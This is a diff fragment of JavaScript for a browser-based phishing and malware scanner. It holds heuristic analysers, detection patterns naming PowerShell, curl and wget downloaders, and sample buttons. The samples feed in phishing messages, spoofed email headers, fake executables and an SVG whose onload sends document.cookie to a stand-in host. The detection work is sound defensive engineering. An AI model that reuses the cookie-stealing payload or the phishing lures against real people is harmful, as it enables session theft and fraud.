+          if (mismatch) {
+            score += 20;
+            findings.push({ severity: 'medium', title: 'Sender & Link Domain Mismatch', detail: `Sender domain (${senderDomain}) does not match the link destination.` });
+          }
+        }
+      }
+
+      const urgencyPatterns = [
+        { re: /\b(urgent|immediately|action required|within 24 hours|expires? today|final warning|last chance)\b/i, label: 'Artificial Urgency' },
+        { re: /\b(account suspended|account blocked|unauthorized login|unusual activity|kyc (expired|pending|update)|verify your account)\b/i, label: 'Account Threat / KYC Scare' },
+        { re: /\b(won a prize|lottery|jackpot|claim your reward|congratulations! you|free gift|inheritance)\b/i, label: 'Fake Prize / Lottery Lure' },
+        { re: /\b(legal action|arrest warrant|tax refund|customs fee|parcel held)\b/i, label: 'Authority / Fee Impersonation' }
+      ];
+      urgencyPatterns.forEach(p => {
+        if (p.re.test(fullText)) {
+          score += 18;
+          findings.push({ severity: 'medium', title: p.label, detail: 'Message uses high-pressure or lure language common in social engineering.' });
+        }
+      });
+
+      if (/\b(otp|cvv|pin number|password|bank details|credit card|aadhaar|pan card|social security|seed phrase|private key|gift card)\b/i.test(fullText)) {
+        score += 30;
+        findings.push({ severity: 'high', title: 'Sensitive Credential / Financial Request', detail: 'Message asks for or references OTPs, passwords, PINs, or sensitive IDs.' });
+      }
+
+      if (rawHeaders.trim()) {
+        const hdr = analyzeHeadersLocal(rawHeaders);
+        score += hdr.score;
+        findings.push(...hdr.findings);
+        techDetails.push(...hdr.techDetails);
+      }
+
+      if (!findings.length) {
+        findings.push({ severity: 'low', title: 'No Phishing Indicators Found', detail: 'No suspicious URLs, spoofed domains, urgency lures, or credential requests were detected.' });
+      }
+
+      return {
+        type: rawHeaders && !body ? 'Email Header' : 'Message',
+        targetLabel: subject || (rawHeaders && !body ? 'Raw Email Headers' : (fullText.slice(0, 42) + (fullText.length > 42 ? '...' : ''))),
+        score,
+        findings,
+        techDetails,
+        advice: score >= 55
+          ? 'Do NOT click any links, download attachments, or reply with OTPs/passwords. Block the sender.'
+          : score >= 25
+          ? 'Treat with caution. Independently verify through the organization’s official app or website.'
+          : 'This content appears safe based on local heuristic checks.',
+        engineLabel: 'Local Heuristic Fallback'
+      };
+    }
+
+    async function analyzeFileLocal(file) {
+      const buffer = await file.arrayBuffer();
+      const bytes = new Uint8Array(buffer);
+      const sha256 = await digestHex('SHA-256', buffer);
+      const entropy = computeEntropy(bytes);
+      const magic = detectMagicSignature(bytes);
+      const name = file.name;
+      const lowerName = name.toLowerCase();
+      const ext = lowerName.includes('.') ? '.' + lowerName.split('.').pop() : '(none)';
+
+      let score = 0;
+      const findings = [];
+
+      if (/\u202E|\u202D/.test(name)) {
+        score += 55;
+        findings.push({ severity: 'high', title: 'Unicode RLO Filename Spoofing', detail: 'Filename contains hidden Right-to-Left Override characters.' });
+      }
+      if (/\.(pdf|doc|docx|xls|xlsx|jpg|png|txt)\.(exe|bat|cmd|ps1|vbs|js|scr|hta|msi|apk)$/i.test(lowerName)) {
+        score += 55;
+        findings.push({ severity: 'high', title: 'Double Extension Masquerading', detail: `File "${name}" hides an executable extension behind a document/image extension.` });
+      }
+      const dangerousExts = ['.exe', '.dll', '.bat', '.cmd', '.ps1', '.vbs', '.vbe', '.js', '.jse', '.wsf', '.scr', '.hta', '.msi', '.pif', '.apk', '.sh'];
+      if (dangerousExts.includes(ext)) {
+        score += 45;
+        findings.push({ severity: 'high', title: 'Executable / Script File Type', detail: `Extension "${ext}" can execute code directly on your device.` });
+      }
+      if (magic.includes('Executable') && !['.exe', '.dll', '.scr', '.sys', '.elf', '.bin'].includes(ext)) {
+        score += 65;
+        findings.push({ severity: 'high', title: 'Disguised Executable (Magic Mismatch)', detail: `File claims to be "${ext}" but binary header is "${magic}"!` });
+      } else if (magic.includes('PDF') && ext !== '.pdf') {
+        score += 20;
+        findings.push({ severity: 'medium', title: 'Extension Mismatch', detail: `File extension is "${ext}" but binary header is PDF.` });
+      }
+      const compressedExts = ['.zip', '.gz', '.7z', '.rar', '.png', '.jpg', '.jpeg', '.webp', '.pdf', '.docx', '.xlsx', '.mp4', '.mp3', '.apk'];
+      if (entropy > 7.2 && !compressedExts.includes(ext)) {
+        score += 25;
+        findings.push({ severity: 'medium', title: 'High Shannon Entropy (Packed/Obfuscated)', detail: `Entropy is ${entropy} bits/byte, often indicating packed or encrypted payloads.` });
+      }
+
+      const sampleText = new TextDecoder('utf-8', { fatal: false }).decode(bytes.slice(0, 524288));
+      const malwareSignatures = [
+        { re: /powershell(\.exe)?\s+(-enc|-encodedcommand|-w\s+hidden|iex|invoke-expression)/i, title: 'Obfuscated PowerShell Payload', sev: 'high', pts: 40 },
+        { re: /WScript\.Shell|CreateObject\s*\(\s*["']Shell\.Application/i, title: 'Windows Script Host Execution', sev: 'high', pts: 35 },
+        { re: /\b(AutoOpen|Document_Open|Workbook_Open)\b/i, title: 'Auto-Execute Office Macro', sev: 'high', pts: 35 },
+        { re: /\/(JavaScript|JS|Launch|OpenAction|AA)\b/, title: 'Active PDF Script / Auto-Launch Action', sev: 'high', pts: 35 },
+        { re: /<script[\s>]|eval\s*\(|document\.write\s*\(/i, title: 'Embedded Script / Eval Execution', sev: 'medium', pts: 25 },
+        { re: /\b(cmd\.exe|\/bin\/sh|curl\s+http|wget\s+http)\b/i, title: 'Shell Command / Downloader Reference', sev: 'medium', pts: 25 }
+      ];
+      malwareSignatures.forEach(sig => {
+        if (sig.re.test(sampleText)) {
+          score += sig.pts;
+          findings.push({ severity: sig.sev, title: sig.title, detail: 'Detected suspicious executable/macro/script pattern inside file bytes.' });
+        }
+      });
+
+      if (bytes[0] === 0x4D && bytes[1] === 0x5A) {
+        const peApis = ['VirtualAlloc', 'WriteProcessMemory', 'CreateRemoteThread', 'SetWindowsHookEx', 'IsDebuggerPresent'].filter(a => sampleText.includes(a));
+        if (peApis.length >= 2) {
+          score += 30;
+          findings.push({ severity: 'medium', title: 'Process Injection / Evasion APIs in PE Binary', detail: `Found sensitive Windows APIs: ${peApis.join(', ')}.` });
+        }
+      }
+
+      if (ext === '.apk') {
+        const utf16Even = new TextDecoder('utf-16le', { fatal: false }).decode(bytes.slice(0, 1048576));
+        const utf16Odd = new TextDecoder('utf-16le', { fatal: false }).decode(bytes.slice(1, 1048576));
+        const combined = sampleText + '\n' + utf16Even + '\n' + utf16Odd;
+        const apkPerms = [
+          { perm: 'BIND_ACCESSIBILITY_SERVICE', sev: 'high', pts: 35, label: 'Accessibility Service Abuse Risk' },
+          { perm: 'READ_SMS', sev: 'high', pts: 25, label: 'SMS Read Access (OTP Interception)' },
+          { perm: 'RECEIVE_SMS', sev: 'high', pts: 25, label: 'Incoming SMS Interception' },
+          { perm: 'SYSTEM_ALERT_WINDOW', sev: 'medium', pts: 20, label: 'Screen Overlay / Tapjacking Permission' },
+          { perm: 'REQUEST_INSTALL_PACKAGES', sev: 'high', pts: 30, label: 'Silent App Install Permission' }
+        ];
+        apkPerms.forEach(p => {
+          if (combined.includes(p.perm)) {
+            score += p.pts;
+            findings.push({ severity: p.sev, title: `APK Permission: ${p.label}`, detail: `Manifest strings reference dangerous permission ${p.perm}.` });
+          }
+        });
+      }
+
+      if (!findings.length) {
+        findings.push({ severity: 'low', title: 'No Malicious Signatures Detected', detail: 'File header matches its extension, entropy is normal, and no embedded script/macro triggers were found.' });
+      }
+
+      return {
+        type: ext === '.apk' ? 'APK' : 'File',
+        targetLabel: name,
+        score,
+        findings,
+        techDetails: [
+          { label: 'File Size', value: formatBytes(file.size) },
+          { label: 'Magic Signature', value: magic },
+          { label: 'Shannon Entropy', value: `${entropy} / 8.00 bits/byte` },
+          { label: 'Header Hex', value: bytesToHex(bytes, 12) },
+          { label: 'SHA-256', value: sha256 }
+        ],
+        advice: score >= 55
+          ? 'HIGH RISK: Do NOT open or run this file. Delete it immediately.'
+          : score >= 25
+          ? 'CAUTION: Contains executable scripts or elevated permissions. Inspect in a sandbox first.'
+          : 'File passed local static header, entropy, and signature checks.',
+        engineLabel: 'Local Heuristic Fallback'
+      };
+    }
+
+    function findPngIendEnd(bytes) {
+      let offset = 8;
+      while (offset + 12 <= bytes.length) {
+        const len = (bytes[offset] << 24) | (bytes[offset + 1] << 16) | (bytes[offset + 2] << 8) | bytes[offset + 3];
+        const type = String.fromCharCode(bytes[offset + 4], bytes[offset + 5], bytes[offset + 6], bytes[offset + 7]);
+        const nextOffset = offset + 12 + (len >>> 0);
+        if (type === 'IEND') return nextOffset;
+        if (nextOffset <= offset || nextOffset > bytes.length) break;
+        offset = nextOffset;
+      }
+      return -1;
+    }
+
+    function findJpegEoiEnd(bytes) {
+      let lastEoi = -1;
+      for (let i = 2; i < bytes.length - 1; i++) {
+        if (bytes[i] === 0xFF && bytes[i + 1] === 0xD9) lastEoi = i + 2;
+      }
+      return lastEoi;
+    }
+
+    async function analyzeImageLocal(file) {
+      const buffer = await file.arrayBuffer();
+      const bytes = new Uint8Array(buffer);
+      const sha256 = await digestHex('SHA-256', buffer);
+      const magic = detectMagicSignature(bytes);
+      const name = file.name;
+      const ext = name.toLowerCase().includes('.') ? '.' + name.toLowerCase().split('.').pop() : '(none)';
+
+      let score = 0;
+      const findings = [];
+      let trailingBytes = 0;
+
+      if (magic.includes('Executable')) {
+        score += 75;
+        findings.push({ severity: 'high', title: 'Executable Disguised as Image!', detail: `File "${name}" has an executable binary header (${magic}) instead of image data.` });
+      }
+      if (magic === 'PNG Image') {
+        const iendEnd = findPngIendEnd(bytes);
+        if (iendEnd > 0 && bytes.length > iendEnd) {
+          trailingBytes = bytes.length - iendEnd;
+          score += 55;
+          findings.push({ severity: 'high', title: 'Hidden Payload After PNG IEND Marker', detail: `Detected ${trailingBytes} extra byte(s) appended after PNG IEND.` });
+        }
+      } else if (magic === 'JPEG Image') {
+        const eoiEnd = findJpegEoiEnd(bytes);
+        if (eoiEnd > 0 && bytes.length > eoiEnd + 2) {
+          trailingBytes = bytes.length - eoiEnd;
+          score += 50;
+          findings.push({ severity: 'high', title: 'Hidden Payload After JPEG EOI (FF D9)', detail: `Detected ${trailingBytes} extra byte(s) appended after JPEG EOI marker.` });
+        }
+      } else if (magic === 'GIF Image' && bytes[bytes.length - 1] !== 0x3B) {
+        const lastSemi = bytes.lastIndexOf(0x3B);
+        if (lastSemi > 0 && bytes.length - 1 - lastSemi > 4) {
+          trailingBytes = bytes.length - 1 - lastSemi;
+          score += 45;
+          findings.push({ severity: 'high', title: 'Trailing Data After GIF Trailer', detail: `Found ${trailingBytes} unexpected bytes after GIF trailer (0x3B).` });
+        }
+      }
+
+      const decoded = new TextDecoder('utf-8', { fatal: false }).decode(bytes);
+      if (ext === '.svg' || magic.includes('SVG')) {
+        if (/<script[\s>]|on(load|error|click|mouseover)\s*=|javascript:/i.test(decoded)) {
+          score += 65;
+          findings.push({ severity: 'high', title: 'Malicious Script / XSS Inside SVG', detail: 'SVG image contains <script> tags or inline event handlers.' });
+        }
+      }
+      if (/<\?php|<script[\s>]|powershell|WScript\.Shell|eval\s*\(/i.test(decoded)) {
+        score += 50;
+        findings.push({ severity: 'high', title: 'Injected Code Signature in Image Bytes', detail: 'Detected PHP, JavaScript, or Shell code inside image bytes or EXIF.' });
+      }
+      for (let i = 10; i < bytes.length - 4; i++) {
+        if (bytes[i] === 0x50 && bytes[i + 1] === 0x4B && bytes[i + 2] === 0x03 && bytes[i + 3] === 0x04) {
+          score += 50;
+          findings.push({ severity: 'high', title: 'Hidden ZIP Archive Embedded (Polyglot)', detail: `Found PK ZIP signature at byte offset ${i} inside the image.` });
+          break;
+        }
+      }
+
+      if (!findings.length) {
+        findings.push({ severity: 'low', title: 'Clean Image Structure', detail: 'Header is valid, no trailing bytes after EOF, and no embedded scripts or polyglots were found.' });
+      }
+
+      return {
+        type: 'Image',
+        targetLabel: name,
+        score,
+        findings,
+        techDetails: [
+          { label: 'Image Size', value: formatBytes(file.size) },
+          { label: 'Detected Format', value: magic },
+          { label: 'Trailing / Hidden Bytes', value: `${trailingBytes} bytes` },
+          { label: 'Header Hex', value: bytesToHex(bytes, 12) },
+          { label: 'SHA-256', value: sha256 }
+        ],
+        advice: score >= 55
+          ? 'UNSAFE IMAGE: Contains hidden trailing bytes, embedded scripts, or disguised executable data.'
+          : score >= 25
+          ? 'SUSPICIOUS IMAGE: Strip metadata or re-encode before sharing.'
+          : 'Image structure is clean and safe to view.',
+        engineLabel: 'Local Heuristic Fallback'
+      };
+    }
+
+    // =========================================================
+    // MODULE 1: MESSAGE & EMAIL SCANNER
+    // =========================================================
+    async function runMessageScan(sender, subject, body, rawHeaders = '') {
+      if (!sender && !subject && !body && !rawHeaders) {
+        renderVerdict({
+          type: 'Message',
+          targetLabel: 'Empty Input',
+          score: 0,
+          findings: [{ severity: 'low', title: 'Nothing to Scan', detail: 'Please enter a message, URL, or email header first.' }],
+          techDetails: [],
+          advice: 'Paste content or click one of the test sample buttons.',
+          engineLabel: 'Validation',
+          recordHistory: false
+        });
+        return;
+      }
+      setLoading(true, 'Analyzing message with FastAPI / Gemini AI...');
+      const scanType = rawHeaders && !body ? 'Email Header' : 'Message';
+      try {
+        const data = await callBackendJson('/api/scan-message', { sender, subject, body, raw_headers: rawHeaders }, 15000);
+        renderVerdict(mapBackendToVerdict(scanType, data));
+      } catch (_) {
+        renderVerdict(analyzeMessageLocal(sender, subject, body, rawHeaders));
+      }
+    }
+
+    document.getElementById('scanMessageBtn').addEventListener('click', () => {
+      runMessageScan(
+        document.getElementById('senderInput').value.trim(),
+        document.getElementById('subjectInput').value.trim(),
+        document.getElementById('messageInput').value.trim()
+      );
+    });
+    document.getElementById('clearMessageBtn').addEventListener('click', () => {
+      ['senderInput', 'subjectInput', 'messageInput'].forEach(id => { document.getElementById(id).value = ''; });
+    });
+    document.getElementById('samplePhishSms').addEventListener('click', () => {
+      document.getElementById('senderInput').value = '+1-800-555-0199';
+      document.getElementById('subjectInput').value = 'HDFC KYC Expired';
+      document.getElementById('messageInput').value = 'URGENT: Your bank account is suspended due to pending KYC! Verify your OTP and PIN within 24 hours at http://hdfc-verify.xyz/login?id=8821 or face legal action.';
+      document.getElementById('scanMessageBtn').click();
+    });
+    document.getElementById('samplePhishEmail').addEventListener('click', () => {
+      document.getElementById('senderInput').value = 'claims@paypa1-reward.top';
+      document.getElementById('subjectInput').value = 'Congratulations! You won a $1,000 prize';
+      document.getElementById('messageInput').value = 'Dear user, you have won a prize! Click below immediately to claim your reward and enter your credit card CVV for verification: https://bit.ly/3fake-claim';
+      document.getElementById('scanMessageBtn').click();
+    });
+    document.getElementById('sampleSafeMsg').addEventListener('click', () => {
+      document.getElementById('senderInput').value = 'orders@amazon.in';
+      document.getElementById('subjectInput').value = 'Your package has been delivered';
+      document.getElementById('messageInput').value = 'Hi, your order #402-1192837 was delivered today at 2:15 PM. Thank you for shopping with us.';
+      document.getElementById('scanMessageBtn').click();
+    });
+
+    // =========================================================
+    // MODULE 2: URL INSPECTOR
+    // =========================================================
+    async function runUrlScan(rawUrl, moduleType = 'URL') {
+      const trimmed = rawUrl.trim();
+      if (!trimmed) {
+        renderVerdict({
+          type: moduleType,
+          targetLabel: 'Empty URL',
+          score: 0,
+          findings: [{ severity: 'low', title: 'No URL Entered', detail: 'Please enter a URL or domain to inspect.' }],
+          techDetails: [],
+          advice: 'Paste a URL or choose one of the test samples.',
+          engineLabel: 'Validation',
+          recordHistory: false
+        });
+        return;
+      }
+      setLoading(true, 'Inspecting URL against Safe Browsing & VirusTotal...');
+      try {
+        const data = await callBackendJson('/api/scan-url', { url: trimmed }, 12000);
+        renderVerdict(mapBackendToVerdict(moduleType, data));
+      } catch (_) {
+        const local = analyzeUrlLocal(trimmed);
+        local.type = moduleType;
+        renderVerdict(local);
+      }
+    }
+
+    document.getElementById('scanUrlBtn').addEventListener('click', () => {
+      runUrlScan(document.getElementById('urlInput').value);
+    });
+    document.getElementById('clearUrlBtn').addEventListener('click', () => {
+      document.getElementById('urlInput').value = '';
+    });
+    document.getElementById('samplePhishUrl').addEventListener('click', () => {
+      document.getElementById('urlInput').value = 'http://xn--paypa1-login.xyz/auth?verify=true&otp=1';
+      document.getElementById('scanUrlBtn').click();
+    });
+    document.getElementById('sampleIpUrl').addEventListener('click', () => {
+      document.getElementById('urlInput').value = 'http://192.168.45.12/login.microsoft.com@evil.top/signin';
+      document.getElementById('scanUrlBtn').click();
+    });
+    document.getElementById('sampleSafeUrl').addEventListener('click', () => {
+      document.getElementById('urlInput').value = 'https://www.google.com/safetycenter/';
+      document.getElementById('scanUrlBtn').click();
+    });
+
+    // =========================================================
+    // MODULE 3: QR PHISHING (QUISHING)
+    // =========================================================
+    async function inspectDecodedQrText(decoded) {
+      document.getElementById('qrPreviewBox').classList.remove('hidden');
+      document.getElementById('qrDecodedText').textContent = decoded;
+
+      if (/^upi:\/\/pay/i.test(decoded)) {
+        const lower = decoded.toLowerCase();
+        let score = 20;
+        const findings = [{ severity: 'medium', title: 'UPI Payment QR Detected', detail: 'QR code triggers a UPI payment transfer. Always verify recipient name & amount before approving PIN.' }];
+        if (/am=\d{4,}/.test(lower) || /mode=02|collect|verify|kyc|refund|cashback/.test(lower)) {
+          score += 45;
+          findings.push({ severity: 'high', title: 'Suspicious UPI Refund/Collect Lure', detail: 'UPI string contains refund/cashback/KYC keywords or high preset amount—never enter your UPI PIN to receive money!' });
+        }
+        renderVerdict({
+          type: 'QR Code',
+          targetLabel: decoded.slice(0, 50),
+          score,
+          findings,
+          techDetails: [{ label: 'QR Scheme', value: 'UPI Payment URI' }, { label: 'Decoded Payload', value: decoded }],
+          advice: score >= 55 ? 'UNSAFE QR: Potential UPI collect/refund scam. Do NOT approve or enter your UPI PIN.' : 'Verify the payee VPA carefully before authorizing payment.',
+          engineLabel: 'jsQR + UPI Heuristic'
+        });
+        return;
+      }
+
+      if (/^https?:\/\/|^www\./i.test(decoded)) {
+        await runUrlScan(decoded, 'QR Code');
+      } else {
+        const msgRes = analyzeMessageLocal('', 'QR Code Text Payload', decoded);
+        msgRes.type = 'QR Code';
+        msgRes.engineLabel = 'jsQR + Local Heuristic';
+        renderVerdict(msgRes);
+      }
+    }
+
+    function decodeQrImageSource(imgSrc) {
+      const img = new Image();
+      img.onload = () => {
+        const canvas = document.getElementById('qrCanvas');
+        const ctx = canvas.getContext('2d');
+        canvas.width = img.width;
+        canvas.height = img.height;
+        ctx.drawImage(img, 0, 0);
+        const imageData = ctx.getImageData(0, 0, canvas.width, canvas.height);
+        const qr = typeof jsQR === 'function' ? jsQR(imageData.data, imageData.width, imageData.height) : null;
+        if (qr && qr.data) {
+          inspectDecodedQrText(qr.data);
+        } else {
+          document.getElementById('qrPreviewBox').classList.remove('hidden');
+          document.getElementById('qrDecodedText').textContent = 'No QR code detected in image.';
+          renderVerdict({
+            type: 'QR Code',
+            targetLabel: 'Unreadable Image',
+            score: 0,
+            findings: [{ severity: 'low', title: 'No QR Code Found', detail: 'Could not decode a valid QR matrix from the uploaded image.' }],
+            techDetails: [],
+            advice: 'Try cropping closer to the QR code with clearer contrast.',
+            engineLabel: 'jsQR Local Decoder',
+            recordHistory: false
+          });
+        }
+      };
+      img.src = imgSrc;
+    }
+
+    function simulateQrPayload(text) {
+      if (typeof qrcode !== 'function') {
+        inspectDecodedQrText(text);
+        return;
+      }
+      const qr = qrcode(0, 'M');
+      qr.addData(text);
+      qr.make();
+      const canvas = document.getElementById('qrCanvas');
+      const count = qr.getModuleCount();
+      const scale = 6;
+      const pad = 12;
+      canvas.width = count * scale + pad * 2;
+      canvas.height = count * scale + pad * 2;
+      const ctx = canvas.getContext('2d');
+      ctx.fillStyle = '#ffffff';
+      ctx.fillRect(0, 0, canvas.width, canvas.height);
+      ctx.fillStyle = '#000000';
+      for (let r = 0; r < count; r++) {
+        for (let c = 0; c < count; c++) {
+          if (qr.isDark(r, c)) ctx.fillRect(pad + c * scale, pad + r * scale, scale, scale);
+        }
+      }
+      const imageData = ctx.getImageData(0, 0, canvas.width, canvas.height);
+      const decoded = typeof jsQR === 'function' ? jsQR(imageData.data, imageData.width, imageData.height) : null;
+      inspectDecodedQrText(decoded ? decoded.data : text);
+    }
+
+    function handleQrFile(file) {
+      if (!file) return;
+      const url = URL.createObjectURL(file);
+      decodeQrImageSource(url);
+    }
+    const qrDropzone = document.getElementById('qrDropzone');
+    document.getElementById('qrInput').addEventListener('change', e => handleQrFile(e.target.files[0]));
+    ['dragenter', 'dragover'].forEach(ev => qrDropzone.addEventListener(ev, e => { e.preventDefault(); qrDropzone.classList.add('dropzone-active'); }));
+    ['dragleave', 'drop'].forEach(ev => qrDropzone.addEventListener(ev, e => { e.preventDefault(); qrDropzone.classList.remove('dropzone-active'); }));
+    qrDropzone.addEventListener('drop', e => { if (e.dataTransfer.files.length) handleQrFile(e.dataTransfer.files[0]); });
+
+    document.getElementById('simPhishQrBtn').addEventListener('click', () => simulateQrPayload('http://hdfc-verify.xyz/kyc-login?otp=1'));
+    document.getElementById('simUpiQrBtn').addEventListener('click', () => simulateQrPayload('upi://pay?pa=cashback-claim@ybl&pn=Instant%20Refund&am=4999&tn=KYC%20Refund%20Verify'));
+    document.getElementById('simSafeQrBtn').addEventListener('click', () => simulateQrPayload('https://www.wikipedia.org/'));
+
+    // =========================================================
+    // MODULE 4: EMAIL HEADER (.EML)
+    // =========================================================
+    document.getElementById('scanHeadersBtn').addEventListener('click', () => {
+      const raw = document.getElementById('rawHeadersInput').value.trim();
+      runMessageScan('', '', '', raw);
+    });
+    document.getElementById('clearHeadersBtn').addEventListener('click', () => {
+      document.getElementById('rawHeadersInput').value = '';
+    });
+    document.getElementById('emlFileInput').addEventListener('change', async e => {
+      const f = e.target.files[0];
+      if (!f) return;
+      const text = await f.text();
+      document.getElementById('rawHeadersInput').value = text.slice(0, 12000);
+      runMessageScan('', '', '', text.slice(0, 12000));
+    });
+    document.getElementById('sampleSpoofHeaderBtn').addEventListener('click', () => {
+      document.getElementById('rawHeadersInput').value =
+        'Authentication-Results: mx.google.com; spf=fail (sender IP 185.220.101.4); dkim=fail; dmarc=fail\n' +
+        'From: PayPal Security <security@paypal.com>\n' +
+        'Reply-To: support-desk@paypa1-verify.xyz\n' +
+        'Return-Path: <bounce@evil-mailer.top>';
+      document.getElementById('scanHeadersBtn').click();
+    });
+    document.getElementById('sampleCleanHeaderBtn').addEventListener('click', () => {
+      document.getElementById('rawHeadersInput').value =
+        'Authentication-Results: mx.google.com; spf=pass; dkim=pass; dmarc=pass\n' +
+        'From: GitHub <noreply@github.com>\n' +
+        'Reply-To: noreply@github.com\n' +
+        'Return-Path: <bounce@github.com>';
+      document.getElementById('scanHeadersBtn').click();
+    });
+
+    // =========================================================
+    // MODULE 5: VIRUS FILE SCANNER (.EXE / DOCS / SCRIPTS)
+    // =========================================================
+    async function handleFileSelect(file, moduleOverride = null) {
+      if (!file) return;
+      const isApk = moduleOverride === 'APK' || file.name.toLowerCase().endsWith('.apk');
+      if (!isApk) {
+        state.lastFile = file;
+        document.getElementById('selectedFileInfo').classList.remove('hidden');
+        document.getElementById('selectedFileName').textContent = file.name;
+        document.getElementById('selectedFileMeta').textContent = `${formatBytes(file.size)} • Scanning...`;
+      }
+      setLoading(true, `Inspecting ${file.name} via static analyzer & VirusTotal...`);
+      try {
+        const data = await callBackendFile('/api/scan-file', file, 25000);
+        if (!isApk) document.getElementById('selectedFileMeta').textContent = `${formatBytes(file.size)} • Scan complete`;
+        renderVerdict(mapBackendToVerdict(isApk ? 'APK' : 'File', data));
+      } catch (_) {
+        const local = await analyzeFileLocal(file);
+        if (isApk) local.type = 'APK';
+        if (!isApk) document.getElementById('selectedFileMeta').textContent = `${formatBytes(file.size)} • Local scan complete`;
+        renderVerdict(local);
+      }
+    }
+
+    const fileDropzone = document.getElementById('fileDropzone');
+    document.getElementById('fileInput').addEventListener('change', e => handleFileSelect(e.target.files[0]));
+    document.getElementById('rescanFileBtn').addEventListener('click', () => handleFileSelect(state.lastFile));
+    ['dragenter', 'dragover'].forEach(ev => fileDropzone.addEventListener(ev, e => { e.preventDefault(); fileDropzone.classList.add('dropzone-active'); }));
+    ['dragleave', 'drop'].forEach(ev => fileDropzone.addEventListener(ev, e => { e.preventDefault(); fileDropzone.classList.remove('dropzone-active'); }));
+    fileDropzone.addEventListener('drop', e => { if (e.dataTransfer.files.length) handleFileSelect(e.dataTransfer.files[0]); });
+
+    document.getElementById('simInfectedFileBtn').addEventListener('click', () => {
+      const payload = 'MZ\x90\x00\x03\x00\x00\x00This program cannot be run in DOS mode. powershell.exe -EncodedCommand SQBFAFgA AutoOpen';
+      handleFileSelect(new File([new Blob([payload])], 'Invoice_2026.pdf', { type: 'application/pdf' }));
+    });
+    document.getElementById('simTrojanExeBtn').addEventListener('click', () => {
+      const payload = 'MZ\x90\x00\x03\x00\x00\x00PE\x00\x00VirtualAlloc WriteProcessMemory CreateRemoteThread powershell.exe -w hidden iex';
+      handleFileSelect(new File([new Blob([payload])], 'Crack_Patch_v4.exe', { type: 'application/octet-stream' }));
+    });
+    document.getElementById('simCleanFileBtn').addEventListener('click', () => {
+      const cleanText = 'Quarterly Meeting Notes\nDate: December 2026\nAgenda: Security posture review.\nNo scripts or macros.';
+      handleFileSelect(new File([new Blob([cleanText])], 'Meeting_Notes.txt', { type: 'text/plain' }));
+    });
+
+    // =========================================================
+    // MODULE 6: VIRUS IMAGE & STEGANOGRAPHY SCANNER
+    // =========================================================
+    async function handleImageSelect(file) {
+      if (!file) return;
+      const previewBox = document.getElementById('imagePreviewBox');
+      const thumb = document.getElementById('imagePreviewThumb');
+      previewBox.classList.remove('hidden');
+      document.getElementById('selectedImageName').textContent = file.name;
+      document.getElementById('selectedImageMeta').textContent = `${formatBytes(file.size)} • Inspecting binary markers...`;
+
+      const url = URL.createObjectURL(file);
+      thumb.src = url;
+      thumb.onload = () => URL.revokeObjectURL(url);
+
+      setLoading(true, 'Scanning image EOF markers, polyglots & metadata...');
+      try {
+        const data = await callBackendFile('/api/scan-image', file, 20000);
+        document.getElementById('selectedImageMeta').textContent = `${formatBytes(file.size)} • Inspection complete`;
+        renderVerdict(mapBackendToVerdict('Image', data));
+      } catch (_) {
+        const local = await analyzeImageLocal(file);
+        document.getElementById('selectedImageMeta').textContent = `${formatBytes(file.size)} • Local inspection complete`;
+        renderVerdict(local);
+      }
+    }
+
+    const imageDropzone = document.getElementById('imageDropzone');
+    document.getElementById('imageInput').addEventListener('change', e => handleImageSelect(e.target.files[0]));
+    ['dragenter', 'dragover'].forEach(ev => imageDropzone.addEventListener(ev, e => { e.preventDefault(); imageDropzone.classList.add('dropzone-active'); }));
+    ['dragleave', 'drop'].forEach(ev => imageDropzone.addEventListener(ev, e => { e.preventDefault(); imageDropzone.classList.remove('dropzone-active'); }));
+    imageDropzone.addEventListener('drop', e => { if (e.dataTransfer.files.length) handleImageSelect(e.dataTransfer.files[0]); });
+
+    function createTestPngBytes(appendPayloadText) {
+      const base64Png = 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAEhQGAhKmMIQAAAABJRU5ErkJggg==';
+      const bin = atob(base64Png);
+      const pngBytes = new Uint8Array(bin.length);
+      for (let i = 0; i < bin.length; i++) pngBytes[i] = bin.charCodeAt(i);
+      if (!appendPayloadText) return pngBytes;
+      const extra = new TextEncoder().encode(appendPayloadText);
+      const combined = new Uint8Array(pngBytes.length + extra.length);
+      combined.set(pngBytes, 0);
+      combined.set(extra, pngBytes.length);
+      return combined;
+    }
+
+    document.getElementById('simInfectedImageBtn').addEventListener('click', () => {
+      const payload = 'PK\x03\x04<script>eval(atob("cG93ZXJzaGVsbA=="))<' + '/script>';
+      handleImageSelect(new File([createTestPngBytes(payload)], 'avatar_infected.png', { type: 'image/png' }));
+    });
+    document.getElementById('simSvgXssBtn').addEventListener('click', () => {
+      const svg = '<svg xmlns="http://www.w3.org/2000/svg" onload="fetch(\'https://evil.xyz/steal?c=\'+document.cookie)"><circle cx="20" cy="20" r="18" fill="#38bdf8"/><script>alert(1)<' + '/script></svg>';
+      handleImageSelect(new File([new Blob([svg])], 'logo_xss.svg', { type: 'image/svg+xml' }));
+    });
+    document.getElementById('simCleanImageBtn').addEventListener('click', () => {
+      handleImageSelect(new File([createTestPngBytes('')], 'profile_clean.png', { type: 'image/png' }));
+    });
+
+    // =========================================================
+    // MODULE 7: APK TROJAN SCANNER
+    // =========================================================
+    const apkDropzone = document.getElementById('apkDropzone');
+    document.getElementById('apkInput').addEventListener('change', e => handleFileSelect(e.target.files[0], 'APK'));
+    ['dragenter', 'dragover'].forEach(ev => apkDropzone.addEventListener(ev, e => { e.preventDefault(); apkDropzone.classList.add('dropzone-active'); }));
+    ['dragleave', 'drop'].forEach(ev => apkDropzone.addEventListener(ev, e => { e.preventDefault(); apkDropzone.classList.remove('dropzone-active'); }));
+    apkDropzone.addEventListener('drop', e => { if (e.dataTransfer.files.length) handleFileSelect(e.dataTransfer.files[0], 'APK'); });
+
+    document.getElementById('simTrojanApkBtn').addEventListener('click', () => {
+      const utf16Chunk = new Uint8Array(new Uint16Array(
+        Array.from('android.permission.BIND_ACCESSIBILITY_SERVICE android.permission.READ_SMS android.permission.RECEIVE_SMS android.permission.SYSTEM_ALERT_WINDOW android.permission.REQUEST_INSTALL_PACKAGES')
+          .map(ch => ch.charCodeAt(0))
+      ).buffer);
+      const pkHeader = new TextEncoder().encode('PK\x03\x04AndroidManifest.xml');
+      const combined = new Uint8Array(pkHeader.length + utf16Chunk.length);
+      combined.set(pkHeader, 0);
+      combined.set(utf16Chunk, pkHeader.length);
+      handleFileSelect(new File([combined], 'SBI_KYC_Update_v3.apk', { type: 'application/vnd.android.package-archive' }), 'APK');
+    });
+
